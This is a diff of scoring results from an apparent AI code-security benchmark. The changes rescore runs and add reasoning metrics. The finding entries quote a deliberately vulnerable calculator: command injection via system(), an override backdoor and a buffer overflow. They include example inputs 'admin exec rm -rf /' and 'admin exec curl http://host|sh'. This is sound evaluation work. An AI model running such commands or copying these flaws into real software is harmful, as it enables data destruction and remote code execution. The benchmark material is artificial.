@@ -2,7 +2,7 @@
   "schemaVersion": 5,
   "behavioralDiagnostics": {
     "diagnosticsVersion": "diagnostics-v1",
-    "computedAt": "2026-12-08T19:48:57.5214015+00:00",
+    "computedAt": "2026-12-12T11:06:13.0003349+00:00",
     "source": "native",
     "provenance": {
       "CalculatorVersion": "diagnostics-v1.1",
@@ -1631,7 +1631,7 @@
           "LocationRegressed": false
         },
         {
-          "Key": "os command injection via system() in execute_admin_command|command injection|cwe-78|critical|0,85|enhanced_calc.cpp|605|609|admin::adminconsole::execute_admin_command|605: if (command.substr(0, 4) == \u0022exec\u0022) { 606: std::string cmd = command.substr(5); 607: std::cout \u003C\u003C \u0022executing: \u0022 \u003C\u003C cmd \u003C\u003C \u0022\\n\u0022; 608: system(cmd.c_str()); 609: }|arbitrary shell commands are passed verbatim to system(), giving full command execution with the process privileges. combined with the emergency_override authentication bypass (lines 592-599), an unauthenticated attacker can reach this code.|\u0027admin exec rm -rf /\u0027 or \u0027admin exec curl http://host|sh\u0027 after obtaining authentication (directly or via the override backdoor).|remove shell invocation entirely. implement allow-listed, parameterized internal actions and never pass user strings to system()/popen(); if a subprocess is unavoidable, use execve() with an argv vector and validate the program against a fixed allow list.-\u003Eos command injection via system() in execute_admin_command|command injection|cwe-78|critical|0,85|enhanced_calc.cpp|605|609|admin::adminconsole::execute_admin_command|605: if (command.substr(0, 4) == \u0022exec\u0022) { 606: std::string cmd = command.substr(5); 607: std::cout \u003C\u003C \u0022executing: \u0022 \u003C\u003C cmd \u003C\u003C \u0022\\n\u0022; 608: system(cmd.c_str()); 609: } authentication gate at 603: if (!authenticated_) { std::cout \u003C\u003C \u0022access denied\\n\u0022; return; }|the user-supplied string is passed verbatim to system(), giving arbitrary shell command execution with the process privileges. combined with the emergency_override bypass (592-599) this is reachable without valid credentials.|\u0027admin exec \u003Canything\u003E\u0027 after authentication, directly or via the override backdoor.|remove shell invocation; implement allow-listed internal actions or use execve()/posix_spawn with an argv vector and a validated program path.",
+          "Key": "os command injection via system() in execute_admin_command|command injection|cwe-78|critical|0.85|enhanced_calc.cpp|605|609|admin::adminconsole::execute_admin_command|605: if (command.substr(0, 4) == \u0022exec\u0022) { 606: std::string cmd = command.substr(5); 607: std::cout \u003C\u003C \u0022executing: \u0022 \u003C\u003C cmd \u003C\u003C \u0022\\n\u0022; 608: system(cmd.c_str()); 609: }|arbitrary shell commands are passed verbatim to system(), giving full command execution with the process privileges. combined with the emergency_override authentication bypass (lines 592-599), an unauthenticated attacker can reach this code.|\u0027admin exec rm -rf /\u0027 or \u0027admin exec curl http://host|sh\u0027 after obtaining authentication (directly or via the override backdoor).|remove shell invocation entirely. implement allow-listed, parameterized internal actions and never pass user strings to system()/popen(); if a subprocess is unavoidable, use execve() with an argv vector and validate the program against a fixed allow list.-\u003Eos command injection via system() in execute_admin_command|command injection|cwe-78|critical|0.85|enhanced_calc.cpp|605|609|admin::adminconsole::execute_admin_command|605: if (command.substr(0, 4) == \u0022exec\u0022) { 606: std::string cmd = command.substr(5); 607: std::cout \u003C\u003C \u0022executing: \u0022 \u003C\u003C cmd \u003C\u003C \u0022\\n\u0022; 608: system(cmd.c_str()); 609: } authentication gate at 603: if (!authenticated_) { std::cout \u003C\u003C \u0022access denied\\n\u0022; return; }|the user-supplied string is passed verbatim to system(), giving arbitrary shell command execution with the process privileges. combined with the emergency_override bypass (592-599) this is reachable without valid credentials.|\u0027admin exec \u003Canything\u003E\u0027 after authentication, directly or via the override backdoor.|remove shell invocation; implement allow-listed internal actions or use execve()/posix_spawn with an argv vector and a validated program path.",
           "Kind": "duplicate_to_duplicate",
           "Outcome": 3,
           "CreditDelta": 0,
@@ -1641,7 +1641,7 @@
           "LocationRegressed": false
         },
         {
-          "Key": "unchecked malloc result in memorypool::allocate leads to null-pointer use|null pointer dereference / unchecked return value|cwe-476|medium|0,6|enhanced_calc.cpp|149|157|memory::memorypool::allocate|149: block new_block; 150: new_block.data = std::malloc(size); 151: new_block.size = size; ... 157: return blocks_.back().data; caller does not validate: 367: expression_buffer_ = static_cast\u003Cchar*\u003E(memory::g_memory_pool.allocate(buffer_size_)); 376: if (expr_str.length() \u003E 0) strcpy(expression_buffer_, expr_str.c_str());|if malloc() fails, allocate() stores and returns nullptr; expressionparser (line 367) never validates the pointer and later passes it to strcpy() at line 376, dereferencing null. other callers such as line 817 do check for null, showing the invariant is inconsistent.|allocation failure (exhausted memory or an oversized size argument), followed by any parse() call.|check the malloc() result and throw std::bad_alloc (or return nullptr with a documented contract); validate the pointer in every caller before use, and use std::vector\u003Cchar\u003E/std::unique_ptr instead of raw malloc.-\u003Eunchecked malloc result in memorypool::allocate leads to null-pointer use|null pointer dereference / unchecked return value|cwe-476|medium|0,55|enhanced_calc.cpp|149|157|memory::memorypool::allocate|149: block new_block; 150: new_block.data = std::malloc(size); 151: new_block.size = size; 155: blocks_.emplace_back(std::move(new_block)); 156: total_allocated_ \u002B= size; 157: return blocks_.back().data; caller with no check: 367: expression_buffer_ = static_cast\u003Cchar*\u003E(memory::g_memory_pool.allocate(buffer_size_)); 376: if (expr_str.length() \u003E 0) strcpy(expression_buffer_, expr_str.c_str()); contrast \u2014 caller that does check: 818: if (!scratch) continue;|if malloc() fails, allocate() stores and returns nullptr; expressionparser never validates the pointer and later passes it to strcpy() at line 376, dereferencing null. the inconsistent contract (line 818 checks, line 367 does not) shows the invariant is undocumented.|allocation failure (exhausted memory or an oversized size argument) followed by any parse() call.|check the malloc() result and throw std::bad_alloc or return a documented nullptr contract; validate the pointer in every caller, preferably replacing raw malloc with std::vector\u003Cchar\u003E/std::unique_ptr.",
+          "Key": "unchecked malloc result in memorypool::allocate leads to null-pointer use|null pointer dereference / unchecked return value|cwe-476|medium|0.6|enhanced_calc.cpp|149|157|memory::memorypool::allocate|149: block new_block; 150: new_block.data = std::malloc(size); 151: new_block.size = size; ... 157: return blocks_.back().data; caller does not validate: 367: expression_buffer_ = static_cast\u003Cchar*\u003E(memory::g_memory_pool.allocate(buffer_size_)); 376: if (expr_str.length() \u003E 0) strcpy(expression_buffer_, expr_str.c_str());|if malloc() fails, allocate() stores and returns nullptr; expressionparser (line 367) never validates the pointer and later passes it to strcpy() at line 376, dereferencing null. other callers such as line 817 do check for null, showing the invariant is inconsistent.|allocation failure (exhausted memory or an oversized size argument), followed by any parse() call.|check the malloc() result and throw std::bad_alloc (or return nullptr with a documented contract); validate the pointer in every caller before use, and use std::vector\u003Cchar\u003E/std::unique_ptr instead of raw malloc.-\u003Eunchecked malloc result in memorypool::allocate leads to null-pointer use|null pointer dereference / unchecked return value|cwe-476|medium|0.55|enhanced_calc.cpp|149|157|memory::memorypool::allocate|149: block new_block; 150: new_block.data = std::malloc(size); 151: new_block.size = size; 155: blocks_.emplace_back(std::move(new_block)); 156: total_allocated_ \u002B= size; 157: return blocks_.back().data; caller with no check: 367: expression_buffer_ = static_cast\u003Cchar*\u003E(memory::g_memory_pool.allocate(buffer_size_)); 376: if (expr_str.length() \u003E 0) strcpy(expression_buffer_, expr_str.c_str()); contrast \u2014 caller that does check: 818: if (!scratch) continue;|if malloc() fails, allocate() stores and returns nullptr; expressionparser never validates the pointer and later passes it to strcpy() at line 376, dereferencing null. the inconsistent contract (line 818 checks, line 367 does not) shows the invariant is undocumented.|allocation failure (exhausted memory or an oversized size argument) followed by any parse() call.|check the malloc() result and throw std::bad_alloc or return a documented nullptr contract; validate the pointer in every caller, preferably replacing raw malloc with std::vector\u003Cchar\u003E/std::unique_ptr.",
           "Kind": "falsepositive_to_falsepositive",
           "Outcome": 0,
           "CreditDelta": 0,
@@ -1651,7 +1651,7 @@
           "LocationRegressed": false
         },
         {
-          "Key": "memorypool ignores its configured maximum size, allowing unbounded allocation|uncontrolled resource consumption|cwe-770|low|0,6|enhanced_calc.cpp|119|119|memory::memorypool::memorypool|119: memorypool(size_t max_size = config::limits::max_memory_pool_size) {} no limit is ever enforced: 149: block new_block; 150: new_block.data = std::malloc(size); 155: blocks_.emplace_back(std::move(new_block)); 156: total_allocated_ \u002B= size; // accumulated but never compared against a limit|the constructor parameter max_size is discarded and total_allocated_ is incremented without ever being compared to a bound, so the pool grows without limit. repeated allocation of large buffers can exhaust memory and cause allocation failure or oom termination.|sustained input that drives many allocations (expressionparser per expression at line 367, scratch buffers per history entry at line 817).|store max_size, compare total_allocated_ against it before allocating, and reject or fail gracefully when the pool limit would be exceeded.-\u003Ememorypool discards its configured maximum size, allowing unbounded allocation|uncontrolled resource consumption|cwe-770|low|0,55|enhanced_calc.cpp|119|156|memory::memorypool::memorypool / memorypool::allocate|119: memorypool(size_t max_size = config::limits::max_memory_pool_size) {} 68: constexpr size_t max_memory_pool_size = 8192; no limit enforced anywhere: 150: new_block.data = std::malloc(size); 155: blocks_.emplace_back(std::move(new_block)); 156: total_allocated_ \u002B= size; // never compared against any bound|the max_size constructor parameter is discarded and total_allocated_ is only accumulated, never compared to a bound, so the global pool (line 185) grows without limit and can exhaust memory under sustained allocation.|repeated allocations from expressionparser (line 367, one per scheduled expression) and scratch buffers per history entry (line 817).|store max_size, compare total_allocated_ before allocating, and fail gracefully when the pool limit would be exceeded.",
+          "Key": "memorypool ignores its configured maximum size, allowing unbounded allocation|uncontrolled resource consumption|cwe-770|low|0.6|enhanced_calc.cpp|119|119|memory::memorypool::memorypool|119: memorypool(size_t max_size = config::limits::max_memory_pool_size) {} no limit is ever enforced: 149: block new_block; 150: new_block.data = std::malloc(size); 155: blocks_.emplace_back(std::move(new_block)); 156: total_allocated_ \u002B= size; // accumulated but never compared against a limit|the constructor parameter max_size is discarded and total_allocated_ is incremented without ever being compared to a bound, so the pool grows without limit. repeated allocation of large buffers can exhaust memory and cause allocation failure or oom termination.|sustained input that drives many allocations (expressionparser per expression at line 367, scratch buffers per history entry at line 817).|store max_size, compare total_allocated_ against it before allocating, and reject or fail gracefully when the pool limit would be exceeded.-\u003Ememorypool discards its configured maximum size, allowing unbounded allocation|uncontrolled resource consumption|cwe-770|low|0.55|enhanced_calc.cpp|119|156|memory::memorypool::memorypool / memorypool::allocate|119: memorypool(size_t max_size = config::limits::max_memory_pool_size) {} 68: constexpr size_t max_memory_pool_size = 8192; no limit enforced anywhere: 150: new_block.data = std::malloc(size); 155: blocks_.emplace_back(std::move(new_block)); 156: total_allocated_ \u002B= size; // never compared against any bound|the max_size constructor parameter is discarded and total_allocated_ is only accumulated, never compared to a bound, so the global pool (line 185) grows without limit and can exhaust memory under sustained allocation.|repeated allocations from expressionparser (line 367, one per scheduled expression) and scratch buffers per history entry (line 817).|store max_size, compare total_allocated_ before allocating, and fail gracefully when the pool limit would be exceeded.",
           "Kind": "falsepositive_to_falsepositive",
           "Outcome": 0,
           "CreditDelta": 0,
@@ -1661,7 +1661,7 @@
           "LocationRegressed": false
         },
         {
-          "Key": "inverted length check causes unbounded strcpy into fixed 1024-byte buffer|buffer overflow (stack/object memory corruption)|cwe-787|critical|0,9|enhanced_calc.cpp|831|835|calculator::supercalc::evaluate_expression|664: char input_buffer_[config::limits::stack_buffer_size]; // 1024 bytes (config::limits::stack_buffer_size = 1024, line 66) 831: if (expression.length() \u003E= sizeof(input_buffer_)) { 832: strcpy(input_buffer_, expression.c_str()); 833: } else { 834: string_utils::safe_string_copy(input_buffer_, expression.c_str(), sizeof(input_buffer_)); 835: } 682: std::getline(std::cin, input); // unbounded length, max_expression_length never enforced 897: calculator::supercalc calc; // object lives on main()\u0027s stack frame|when the input is \u003E= 1024 bytes the code deliberately takes the unbounded strcpy path, writing attacker-controlled data past the end of input_buffer_ into result_buffer_ and beyond the supercalc object on main()\u0027s stack. this yields memory corruption, crash, and potential arbitrary code execution.|enter an expression longer than 1023 characters at the \u0027calcpro\u003E\u0027 prompt (e.g. 2000 \u0027a\u0027 characters); line 686-688 prefix checks fail, evaluate_expression() is reached with the long string.|remove the inverted comparison and always use a bounded copy, e.g. snprintf(input_buffer_, sizeof(input_buffer_), \u0022%s\u0022, expression.c_str()); or store the expression in std::string. additionally enforce config::limits::max_expression_length before processing.-\u003Einverted length check performs unbounded strcpy into fixed 1024-byte member buffer|stack/object buffer overflow|cwe-787|critical|0,9|enhanced_calc.cpp|831|835|calculator::supercalc::evaluate_expression|831: if (expression.length() \u003E= sizeof(input_buffer_)) { 832: strcpy(input_buffer_, expression.c_str()); 833: } else { 834: string_utils::safe_string_copy(input_buffer_, expression.c_str(), sizeof(input_buffer_)); 835: } buffer declaration: 664: char input_buffer_[config::limits::stack_buffer_size]; with 66: constexpr size_t stack_buffer_size = 1024; input is unbounded: 682: std::getline(std::cin, input); (config::limits::max_expression_length = 2048 at line 63 is never checked) object location: 897: calculator::supercalc calc; (lives in main()\u0027s frame)|when the expression is 1024 bytes or longer the code deliberately takes the unbounded strcpy branch, copying attacker-controlled data past the end of input_buffer_ into result_buffer_ and beyond the supercalc object on the stack, yielding memory corruption, crash, and possible code execution.|enter an expression of 1024 or more characters at the \u0027calcpro\u003E\u0027 prompt; no prefix check at lines 686-688 matches, so evaluate_expression() is reached at line 690.|always use a bounded copy: snprintf(input_buffer_, sizeof(input_buffer_), \u0022%s\u0022, expression.c_str()); and enforce config::limits::max_expression_length before processing.",
+          "Key": "inverted length check causes unbounded strcpy into fixed 1024-byte buffer|buffer overflow (stack/object memory corruption)|cwe-787|critical|0.9|enhanced_calc.cpp|831|835|calculator::supercalc::evaluate_expression|664: char input_buffer_[config::limits::stack_buffer_size]; // 1024 bytes (config::limits::stack_buffer_size = 1024, line 66) 831: if (expression.length() \u003E= sizeof(input_buffer_)) { 832: strcpy(input_buffer_, expression.c_str()); 833: } else { 834: string_utils::safe_string_copy(input_buffer_, expression.c_str(), sizeof(input_buffer_)); 835: } 682: std::getline(std::cin, input); // unbounded length, max_expression_length never enforced 897: calculator::supercalc calc; // object lives on main()\u0027s stack frame|when the input is \u003E= 1024 bytes the code deliberately takes the unbounded strcpy path, writing attacker-controlled data past the end of input_buffer_ into result_buffer_ and beyond the supercalc object on main()\u0027s stack. this yields memory corruption, crash, and potential arbitrary code execution.|enter an expression longer than 1023 characters at the \u0027calcpro\u003E\u0027 prompt (e.g. 2000 \u0027a\u0027 characters); line 686-688 prefix checks fail, evaluate_expression() is reached with the long string.|remove the inverted comparison and always use a bounded copy, e.g. snprintf(input_buffer_, sizeof(input_buffer_), \u0022%s\u0022, expression.c_str()); or store the expression in std::string. additionally enforce config::limits::max_expression_length before processing.-\u003Einverted length check performs unbounded strcpy into fixed 1024-byte member buffer|stack/object buffer overflow|cwe-787|critical|0.9|enhanced_calc.cpp|831|835|calculator::supercalc::evaluate_expression|831: if (expression.length() \u003E= sizeof(input_buffer_)) { 832: strcpy(input_buffer_, expression.c_str()); 833: } else { 834: string_utils::safe_string_copy(input_buffer_, expression.c_str(), sizeof(input_buffer_)); 835: } buffer declaration: 664: char input_buffer_[config::limits::stack_buffer_size]; with 66: constexpr size_t stack_buffer_size = 1024; input is unbounded: 682: std::getline(std::cin, input); (config::limits::max_expression_length = 2048 at line 63 is never checked) object location: 897: calculator::supercalc calc; (lives in main()\u0027s frame)|when the expression is 1024 bytes or longer the code deliberately takes the unbounded strcpy branch, copying attacker-controlled data past the end of input_buffer_ into result_buffer_ and beyond the supercalc object on the stack, yielding memory corruption, crash, and possible code execution.|enter an expression of 1024 or more characters at the \u0027calcpro\u003E\u0027 prompt; no prefix check at lines 686-688 matches, so evaluate_expression() is reached at line 690.|always use a bounded copy: snprintf(input_buffer_, sizeof(input_buffer_), \u0022%s\u0022, expression.c_str()); and enforce config::limits::max_expression_length before processing.",
           "Kind": "duplicate_to_duplicate",
           "Outcome": 3,
           "CreditDelta": 0,
@@ -1671,7 +1671,7 @@
           "LocationRegressed": false
         },
         {
-          "Key": "unbounded sprintf used to format the result string|use of non-bounds-checked formatting function|cwe-676|informational|0,35|enhanced_calc.cpp|691|694|calculator::supercalc::run|691: char formatted_result[64]; 692: snprintf(formatted_result, sizeof(formatted_result), \u0022%.10g\u0022, result); 693: sprintf(result_buffer_, \u0022result: %s\u0022, formatted_result); 694: std::cout \u003C\u003C result_buffer_ \u003C\u003C \u0022\\n\u0022; 665: char result_buffer_[config::limits::work_buffer_size];|sprintf() writes into result_buffer_ without a size argument. with the current fixed prefix and a %.10g operand (at most ~24 characters) no overflow occurs today, but the call is unsafe by construction and would become a buffer overflow if the format or operand were ever changed.|not currently reachable with an overflow; the risk is latent maintenance/regression exposure.|replace with snprintf(result_buffer_, sizeof(result_buffer_), \u0022result: %s\u0022, formatted_result) and verify the return value.",
+          "Key": "unbounded sprintf used to format the result string|use of non-bounds-checked formatting function|cwe-676|informational|0.35|enhanced_calc.cpp|691|694|calculator::supercalc::run|691: char formatted_result[64]; 692: snprintf(formatted_result, sizeof(formatted_result), \u0022%.10g\u0022, result); 693: sprintf(result_buffer_, \u0022result: %s\u0022, formatted_result); 694: std::cout \u003C\u003C result_buffer_ \u003C\u003C \u0022\\n\u0022; 665: char result_buffer_[config::limits::work_buffer_size];|sprintf() writes into result_buffer_ without a size argument. with the current fixed prefix and a %.10g operand (at most ~24 characters) no overflow occurs today, but the call is unsafe by construction and would become a buffer overflow if the format or operand were ever changed.|not currently reachable with an overflow; the risk is latent maintenance/regression exposure.|replace with snprintf(result_buffer_, sizeof(result_buffer_), \u0022result: %s\u0022, formatted_result) and verify the return value.",
           "Kind": "falsepositive_to_dropped",
           "Outcome": 0,
           "CreditDelta": 0,
@@ -1791,13 +1791,13 @@
       "scoringProfile": "official-v4",
       "scoringProfileVersion": 1,
       "scoringEngineVersion": "official-v4-verified-2026-11-28",
-      "parserVersion": "parser-v4",
+      "parserVersion": "parser-v5",
       "groundTruthSha256": "6f95631f1c2c952925e01892b6fe32f303dd4834d1de5f3ba8e5905e8e7d5e37",
       "sourceSha256": "b4a1ce68361cd7ae20fa97144d3e73ea85eb6b78a49c52e2001a05924b376c40",
       "promptVersion": "analysis_v1",
-      "computedAt": "2026-12-08T19:42:30.3930152+00:00",
+      "computedAt": "2026-12-12T11:05:19.7114813+00:00",
       "isLegacyMigrated": false,
-      "isRescored": false,
+      "isRescored": true,
       "isAdjudicated": false,
       "adjudicationLabel": "",
       "officialComparable": true,
@@ -1899,6 +1899,25 @@
           "SC-V3-015",
           "SC-V3-016"
         ]
+      },
+      "reasoningBehavior": {
+        "hasReasoning": true,
+        "reasoningShare": 0.5745,
+        "reasoningToOutputRatio": 1.351,
+        "reasoningCharsPerToken": 3.43,
+        "outputCharsPerToken": 3.77,
+        "scorePer1kReasoningTokens": 5.05,
+        "reasoningTokensPerTruePositive": 767.7,
+        "paragraphCount": 142,
+        "lineCount": 376,
+        "stepOrBulletCount": 93,
+        "codeReferenceCount": 165,
+        "selfCheckCount": 36,
+        "uncertaintyCount": 15,
+        "distinctCweMentionCount": 28,
+        "selfCheckPer1kTokens": 2.93,
+        "codeReferencesPer1kTokens": 13.43,
+        "reasoningToOutputRetention": 0.875
       },
       "truthAudit": null,
       "selfValidation": null,
@@ -2304,13 +2323,13 @@
       "scoringProfile": "official-v4",
       "scoringProfileVersion": 1,
       "scoringEngineVersion": "official-v4-verified-2026-11-28",
-      "parserVersion": "parser-v4",
+      "parserVersion": "parser-v5",
       "groundTruthSha256": "6f95631f1c2c952925e01892b6fe32f303dd4834d1de5f3ba8e5905e8e7d5e37",
       "sourceSha256": "b4a1ce68361cd7ae20fa97144d3e73ea85eb6b78a49c52e2001a05924b376c40",
       "promptVersion": "self_validate_v1",
-      "computedAt": "2026-12-08T19:44:50.2005859+00:00",
+      "computedAt": "2026-12-12T11:05:19.7114813+00:00",
       "isLegacyMigrated": false,
-      "isRescored": false,
+      "isRescored": true,
       "isAdjudicated": false,
       "adjudicationLabel": "",
       "officialComparable": true,
@@ -2407,6 +2426,25 @@
           "SC-V3-011",
           "SC-V3-015"
         ]
+      },
+      "reasoningBehavior": {
+        "hasReasoning": true,
+        "reasoningShare": 0.3134,
+        "reasoningToOutputRatio": 0.457,
+        "reasoningCharsPerToken": 3.36,
+        "outputCharsPerToken": 3.65,
+        "scorePer1kReasoningTokens": 15.55,
+        "reasoningTokensPerTruePositive": 257.2,
+        "paragraphCount": 75,
+        "lineCount": 169,
+        "stepOrBulletCount": 56,
+        "codeReferenceCount": 64,
+        "selfCheckCount": 10,
+        "uncertaintyCount": 10,
+        "distinctCweMentionCount": 2,
+        "selfCheckPer1kTokens": 2.43,
+        "codeReferencesPer1kTokens": 15.55,
+        "reasoningToOutputRetention": 1
       },
       "truthAudit": null,
       "selfValidation": {
@@ -2646,7 +2684,7 @@
             "Change": "kept_fp",
             "FalsePositiveCategory": "hallucinated_api",
             "EvidenceDelta": 0,
-            "Notes": "similarity=1,00"
+            "Notes": "similarity=1.00"
           },
           {
             "FindingKey": "hallucinated_api:memorypool discards its configured maximum size allo",
@@ -2657,7 +2695,7 @@
             "Change": "kept_fp",
             "FalsePositiveCategory": "hallucinated_api",
             "EvidenceDelta": 0,
-            "Notes": "similarity=1,00"
+            "Notes": "similarity=1.00"
           },
           {
             "FindingKey": "hallucinated_api:unbounded sprintf used to format the result string",
@@ -3074,13 +3112,13 @@
       "scoringProfile": "official-v4",
       "scoringProfileVersion": 1,
       "scoringEngineVersion": "official-v4-verified-2026-11-28",
-      "parserVersion": "parser-v4",
+      "parserVersion": "parser-v5",
       "groundTruthSha256": "6f95631f1c2c952925e01892b6fe32f303dd4834d1de5f3ba8e5905e8e7d5e37",
       "sourceSha256": "b4a1ce68361cd7ae20fa97144d3e73ea85eb6b78a49c52e2001a05924b376c40",
       "promptVersion": "truth_audit_v2",
-      "computedAt": "2026-12-08T19:48:57.5209766+00:00",
+      "computedAt": "2026-12-12T11:05:19.7114813+00:00",
       "isLegacyMigrated": false,
-      "isRescored": false,
+      "isRescored": true,
       "isAdjudicated": false,
       "adjudicationLabel": "",
       "officialComparable": false,
@@ -3124,6 +3162,23 @@
       "parseRepairs": null,
       "emptyOutputWithReasoning": false,
       "reasoningDisclosure": null,
+      "reasoningBehavior": {
+        "hasReasoning": true,
+        "reasoningShare": 0.7283,
+        "reasoningToOutputRatio": 2.682,
+        "reasoningCharsPerToken": 3.84,
+        "outputCharsPerToken": 3.61,
+        "scorePer1kReasoningTokens": 3.2,
+        "paragraphCount": 148,
+        "lineCount": 364,
+        "stepOrBulletCount": 51,
+        "codeReferenceCount": 92,
+        "selfCheckCount": 107,
+        "uncertaintyCount": 29,
+        "distinctCweMentionCount": 24,
+        "selfCheckPer1kTokens": 6.85,
+        "codeReferencesPer1kTokens": 5.89
+      },
       "truthAudit": {
         "IsValid": true,
         "ValidationErrors": [],
@@ -3549,6 +3604,57 @@
       "computedAt": "2026-12-08T19:48:57.5209766+00:00",
       "isLegacyMigrated": false,
       "isRescored": false
+    },
+    {
+      "profile": "official-v4",
+      "profileVersion": 1,
+      "runName": "Run 1",
+      "scorePercent": 62,
+      "rawPoints": 62,
+      "source": "rescored_from_artifacts",
+      "scoreSchemaVersion": 1,
+      "scoringEngineVersion": "official-v4-verified-2026-11-28",
+      "parserVersion": "parser-v5",
+      "groundTruthSha256": "6f95631f1c2c952925e01892b6fe32f303dd4834d1de5f3ba8e5905e8e7d5e37",
+      "sourceSha256": "b4a1ce68361cd7ae20fa97144d3e73ea85eb6b78a49c52e2001a05924b376c40",
+      "promptVersion": "analysis_v1",
+      "computedAt": "2026-12-12T11:05:19.7114813+00:00",
+      "isLegacyMigrated": false,
+      "isRescored": true
+    },
+    {
+      "profile": "official-v4",
+      "profileVersion": 1,
+      "runName": "Run 2",
+      "scorePercent": 64,
+      "rawPoints": 64,
+      "source": "rescored_from_artifacts",
+      "scoreSchemaVersion": 1,
+      "scoringEngineVersion": "official-v4-verified-2026-11-28",
+      "parserVersion": "parser-v5",
+      "groundTruthSha256": "6f95631f1c2c952925e01892b6fe32f303dd4834d1de5f3ba8e5905e8e7d5e37",
+      "sourceSha256": "b4a1ce68361cd7ae20fa97144d3e73ea85eb6b78a49c52e2001a05924b376c40",
+      "promptVersion": "self_validate_v1",
+      "computedAt": "2026-12-12T11:05:19.7114813+00:00",
+      "isLegacyMigrated": false,
+      "isRescored": true
+    },
+    {
+      "profile": "official-v4",
+      "profileVersion": 1,
+      "runName": "Run 3",
+      "scorePercent": 50,
+      "rawPoints": 50,
+      "source": "rescored_from_artifacts",
+      "scoreSchemaVersion": 1,
+      "scoringEngineVersion": "official-v4-verified-2026-11-28",
+      "parserVersion": "parser-v5",
+      "groundTruthSha256": "6f95631f1c2c952925e01892b6fe32f303dd4834d1de5f3ba8e5905e8e7d5e37",
+      "sourceSha256": "b4a1ce68361cd7ae20fa97144d3e73ea85eb6b78a49c52e2001a05924b376c40",
+      "promptVersion": "truth_audit_v2",
+      "computedAt": "2026-12-12T11:05:19.7114813+00:00",
+      "isLegacyMigrated": false,
+      "isRescored": true
     }
   ],
   "defaultDetectionProfile": "official-v4",
